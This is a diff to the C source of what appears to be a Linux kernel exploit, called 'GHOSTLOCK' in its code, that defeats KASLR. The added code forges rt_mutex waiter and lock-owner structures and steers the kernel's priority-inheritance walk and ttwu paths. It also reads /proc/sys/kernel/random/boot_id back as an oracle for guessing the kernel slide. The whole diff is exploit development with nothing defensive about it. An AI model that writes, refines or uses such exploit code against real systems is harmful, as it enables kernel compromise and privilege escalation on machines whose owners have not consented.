@@ -520,11 +520,10 @@ static void slide_stamp_build(int k) {
   uint64_t leak_p = SLIDE_READ_PAIR_IMAGE + sweep;
   uint64_t bootid_data = SLIDE_RANDOM_BOOT_ID_DATA_IMAGE + sweep;
   uint64_t mirror = SLIDE_MIRROR_LOCK_IMAGE + slide_slide;
-  /* waiter->task: the [9]-exit wake_up_process(W->task) — a zeroed
-   * .bss VA is the only choice safe for EVERY slide hypothesis (a
-   * garbage .data "task" hangs ttwu on its pi_lock, run 28; the real
-   * init_task works only at the true slide). On a zeroed page
-   * state==TASK_RUNNING so ttwu returns immediately. */
+  /* waiter->task: the [9]-exit wake_up_process(W->task). The real
+   * init_task is the right value only when the slide guess is right; on a
+   * wrong guess it is a shifted .data word (runs 28: ttwu hang on its
+   * pi_lock), so it is used only where a wrong guess is already fatal. */
   uint64_t fake_task = mirror + 8;
 
   /* waiter field F lives at gsr + (STAMP_GSR_WAITER_OFF + F) */
@@ -535,7 +534,14 @@ static void slide_stamp_build(int k) {
   q[3] = leak_p;              /* pi_tree_entry.rb_parent_color */
   q[4] = 0;                   /* pi_tree_entry.rb_right */
   q[5] = bootid_data;         /* pi_tree_entry.rb_left */
-  q[6] = fake_task;           /* waiter->task: zeroed page, wake-safe */
+  /* task: init_task when the probe is armed (must be a REAL struct so ttwu
+   * does not hang; if this is reached at all, the walk is mirrored and a
+   * further-store race is live); otherwise a zeroed .bss page for safety. */
+  q[6] = getenv("GHOSTLOCK_PROBE") ? SLIDE_INIT_TASK_IMAGE + slide_slide
+                                  : fake_task;
+  /* PROBE MODE readback: after the fire the parent prints the UUID text.
+   * A correct slide keeps init_task real so step [9] returns normally; a
+   * wrong slide hangs the caller inside ttwu (no reboot needed). */
   q[7] = mirror;              /* waiter->lock (all-zero rt_mutex, walkable) */
   q[8] = 130;                 /* waiter->prio: never equals a nice-class
                                  task prio (120..129) so every fire walks */
@@ -551,6 +557,29 @@ static void slide_stamp_build(int k) {
     q[3] = mirror;
     q[4] = 0;
     q[5] = SLIDE_SYSCTL_BOOTID_IMAGE + sweep;
+  }
+  /* Probe variant GHOSTLOCK_RET8: force step [8]'s walk of the fake lock
+   * down the ww_mutex UNLOCK path -- the only branch in the fire that can
+   * reach a non-inlined call (the acquire path always ends in the inline
+   * post-add fast path). last_waiter = (acquire(waiter) != mtx ||
+   * unlock_state&0x2) && !enable_self, so plant
+   *   owner = ~rot3(waiter->list)
+   *   odd  list => owner != node => acquire TRUE => bogus owner: key compare
+   *                + queued wake, never last_waiter. (The unlock clears
+   *                waiter->list into THIS rotate's source bits; the second
+   *                visit then rotates 0 and the owner becomes ~0, which no
+   *                word matches either, so it cannot spin in a dead loop.)
+   *   even list => owner == node => acquire FALSE => NULL owner: unlock_state
+   *                0x1 => last_waiter => ttwu(waiter->task) => an inlined
+   *                sch->pi_... call at a FIXED return offset.
+   * rol2(rol1(w)) == rol1(rol2(w)), so one expression is exact for
+   * both parities unrestrictedly and it does not branch on undefined data. */
+  if (getenv("GHOSTLOCK_RET8")) {
+    q[4] = leak_p;
+    uint64_t o3 = q[7];
+    o3 = (o3 << 1) | (o3 >> 63);
+    o3 = (o3 << 1) | (o3 >> 63);
+    q[7] = ~o3;  /* fake lock owner */
   }
   if (getenv("GHOSTLOCK_POISON"))
     q[7] = 0xdead0000ULL;    /* alignment probe: the walk's trylock on
@@ -716,6 +745,7 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
         }
         if (n > 0) {
           buf[n] = 0;
+          pr_info("slide post-fire boot_id=%.40s\n", buf);
           if (slide_stock_bootid_len > 0 &&
               strncmp(buf, slide_stock_bootid,
                       (size_t)slide_stock_bootid_len) == 0) {
@@ -1200,6 +1230,19 @@ int slide_leak_kernel_base(void) {
     }
     if (poll_fd >= 0) {
       close(poll_fd);
+    }
+    if (getenv("GHOSTLOCK_PROBE")) {
+      /* probe readback: the UUID text, printed after the fire (silent when
+       * a wrong-slide fake task hangs the caller, which identifies the
+       * wrong candidate without a reboot) */
+      char pb[64];
+      int pfd = open("/proc/sys/kernel/random/boot_id", O_RDONLY | O_CLOEXEC);
+      ssize_t pn = pfd >= 0 ? read(pfd, pb, sizeof(pb) - 1) : -1;
+      if (pfd >= 0)
+        close(pfd);
+      pb[pn > 0 ? pn : 0] = 0;
+      pr_info("slide probe: slide=%016llx bootid=%s\n",
+              (unsigned long long)slide_slide, pb);
     }
     if (changed) {
       /* The served bytes changed: with the buffer payload this is the
